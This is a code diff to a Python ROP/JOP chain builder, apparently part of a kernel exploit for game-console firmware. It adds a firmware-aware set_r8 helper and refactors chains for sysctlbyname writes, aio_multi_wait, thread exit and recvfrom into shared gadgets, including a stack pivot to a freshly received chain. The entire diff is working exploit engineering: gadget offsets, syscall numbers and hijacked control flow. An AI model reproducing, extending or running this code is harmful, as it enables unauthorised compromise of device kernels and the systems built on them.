@@ -12,7 +12,7 @@ def set_firmware(fw):
     global _active_fw, _lc, _lk, _sn
     global LC_POP_RDI, LC_POP_RSI, LC_POP_RDX, LC_POP_RAX, LC_POP_RCX
     global LC_PIVOT, LC_STORE, LC_RET, LC_LOAD_RDI, LC_POP_RBX_R14
-    global LC_ADD_RAX_RDI, LC_CALL_RAX, LC_JMP_RAX
+    global LC_ADD_RAX_RDI, LC_CALL_RAX, LC_JMP_RAX, LC_MOV_R8_RBX_CALL_RAX
     global LK, LK_SYSCTLBYNAME, LK_POP_RBX_R14, LK_KERNEL_DLSYM
     global N_SENDNOTIF, N_PLT_USLEEP, N_PLT_IOCTL, N_PLT_SOCKETEX
     global N_PLT_BIND, N_PLT_LISTEN, N_PLT_ACCEPT, N_PLT_READ, N_PLT_MEMCPY
@@ -38,6 +38,7 @@ def set_firmware(fw):
     LC_LOAD_RDI    = _lc['load_rdi']
     LC_POP_RBX_R14 = _lc['pop_rbx_r14']
     LC_ADD_RAX_RDI = _lc.get('add_rax_rdi')
+    LC_MOV_R8_RBX_CALL_RAX = _lc.get('mov_r8_rbx_call_rax')
     LC_CALL_RAX    = _lc['call_rax']
     LC_JMP_RAX     = _lc['jmp_rax']
 
@@ -193,6 +194,23 @@ class Rop:
     def call_lk(self, name): self.qw(self._lk(name))
     def call_n(self, off): self.qw(self._n(off))
 
+    def set_r8(self, value):
+        """Set R8 via JOP. Uses mov r8,rbx;call r14 (8.xx+) or
+        mov r8,rbx;call rax (7.xx) depending on gadget availability."""
+        if 'mov_r8_rbx_call_r14' in LK:
+            self.qw(self.LK_base + LK_POP_RBX_R14)
+            self.qw(value)
+            self.qw(self._lc(LC_POP_RDI))        # r14 = trash eater
+            self.qw(self.LK_base + LK['mov_r8_rbx_call_r14'])
+        elif LC_MOV_R8_RBX_CALL_RAX is not None:
+            self.qw(self.LK_base + LK_POP_RBX_R14)
+            self.qw(value)
+            self.qw(0)                            # r14 = don't care
+            self.pop_rax(self._lc(LC_POP_RDI))   # rax = trash eater
+            self.qw(self._lc(LC_MOV_R8_RBX_CALL_RAX))
+        else:
+            raise RuntimeError('No R8-loading gadget available for this firmware')
+
     def align(self):
         """Add NOP if needed so the NEXT function call lands at an odd index.
         Call this before starting a pop_rdi/rsi/rdx/rcx + call sequence.
@@ -295,12 +313,8 @@ class Rop:
     def sysctlbyname_write(self, name_addr, val_addr):
         """sysctlbyname(name, 0, 0, &val, 4) — write a sysctl int.
         R8=newlen must be 4 (sizeof(int)). Set via JOP."""
-        LK_MOV_R8_RBX_CALL_R14 = 0x2BEBE
         self.align()
-        self.qw(self.LK_base + LK_POP_RBX_R14)
-        self.qw(4)                            # rbx = 4 → R8 = newlen
-        self.qw(self._lc(LC_POP_RDI))        # r14 = trash eater
-        self.qw(self.LK_base + LK_MOV_R8_RBX_CALL_R14)
+        self.set_r8(4)
         self.pop_rdi(name_addr); self.pop_rsi(0)
         self.pop_rdx(0); self.pop_rcx(val_addr)
         self.call_lk('sysctlbyname')
@@ -322,36 +336,17 @@ class Rop:
     def aio_multi_wait_mode0(self, ids_addr, nids, states_addr, timeout_addr):
         """Call aio_multi_wait(ids, nids, states, mode=0, timeout) via JOP.
 
-        R8 (timeout) has no pop gadget. Uses a 4-step JOP:
-        1. pop rbx=timeout, pop r14=pop_rdi_gadget (trash eater)
-        2. mov r8,rbx; call r14 → sets R8, call eats its own return addr
-        3. pop rax/rdi/rsi/rdx/rcx to set remaining regs
-        4. mov r10,rcx; syscall; ret → raw aio_multi_wait
-        """
-        LK_MOV_R8_RBX_CALL_R14 = 0x2BEBE  # mov r8, rbx; call r14
-
-        # Step 1: set RBX=timeout, R14=pop_rdi (to eat the call's return addr)
+        R8 (timeout) has no pop gadget. Uses set_r8 JOP, then raw syscall."""
         self.align()
-        self.qw(self.LK_base + LK_POP_RBX_R14)
-        self.qw(timeout_addr)
-        self.qw(self._lc(LC_POP_RDI))  # R14 = pop rdi; ret gadget
+        self.set_r8(timeout_addr)
 
-        # Step 2: mov r8, rbx; call r14
-        # call pushes return addr, jumps to pop_rdi which pops it, returns here
-        self.qw(self.LK_base + LK_MOV_R8_RBX_CALL_R14)
-
-        # Step 3: set up syscall args (R8 preserved through pops)
         SYS_AIO_MULTI_WAIT = 0x297
-        LK_CLEAN_SYSCALL = 0x3D7   # mov r10,rcx; syscall; ret (no jb error path)
-
         self.pop_rax(SYS_AIO_MULTI_WAIT)
         self.pop_rdi(ids_addr)
         self.pop_rsi(nids)
         self.pop_rdx(states_addr)
         self.pop_rcx(0)             # mode = 0 → R10
-
-        # Step 4: clean syscall entry (mov r10,rcx; syscall; ret — no jb fallthrough)
-        self.qw(self.LK_base + LK_CLEAN_SYSCALL)
+        self.qw(self.LK_base + LK['clean_syscall'])
 
     def halt(self):
         if (self.pos() // 8) % 2 == 0:
@@ -364,12 +359,11 @@ class Rop:
         WARNING: crashes if the thread holds a lock — use exit_thread_clean()
         for the DHCPv6 timer thread which holds sceNetSync(3)."""
         SYS_THR_EXIT = 431
-        SYSCALL_GADGET = 0x427  # mov r10,rcx; syscall; ret (in libkernel)
         if (self.pos() // 8) % 2 == 0:
             self.nop()
         self.pop_rax(SYS_THR_EXIT)
         self.pop_rdi(0)
-        self.qw(self.LK_base + SYSCALL_GADGET)
+        self.qw(self.LK_base + LK['clean_syscall'])
         self._has_ending = True
 
     def exit_thread_clean(self):
@@ -457,17 +451,12 @@ class Rop:
 
         # recvfrom(conn_fd, dest, size, MSG_WAITALL, NULL, NULL)
         # MSG_WAITALL ensures the kernel waits for ALL bytes — no partial reads.
-        # R8=NULL via JOP (pop rbx=0, mov r8,rbx, call r14 eats return addr).
+        # R8=NULL via JOP.
         MSG_WAITALL = 0x40
-        LK_MOV_R8_RBX_CALL_R14 = 0x2BEBE
         SYS_RECVFROM = 0x1D
-        LK_CLEAN_SYSCALL = 0x3D7
 
         self.align()
-        self.qw(self.LK_base + LK_POP_RBX_R14)
-        self.qw(0)                                # rbx = 0 → R8 = NULL
-        self.qw(self._lc(LC_POP_RDI))            # r14 = trash eater
-        self.qw(self.LK_base + LK_MOV_R8_RBX_CALL_R14)
+        self.set_r8(0)
 
         self.pop_rax(SYS_RECVFROM)
         rd_fd = self.target()
@@ -476,7 +465,7 @@ class Rop:
         self.pop_rsi(0)                           # buf = dest (patched)
         self.pop_rdx(size)                        # len
         self.pop_rcx(MSG_WAITALL)                 # flags → R10
-        self.qw(self.LK_base + LK_CLEAN_SYSCALL) # mov r10,rcx; syscall; ret
+        self.qw(self.LK_base + LK['clean_syscall'])
 
         # pivot to new chain (dest has [+0x38]=new_rsp from wrap())
         pivot_slot = self.pos() + 8
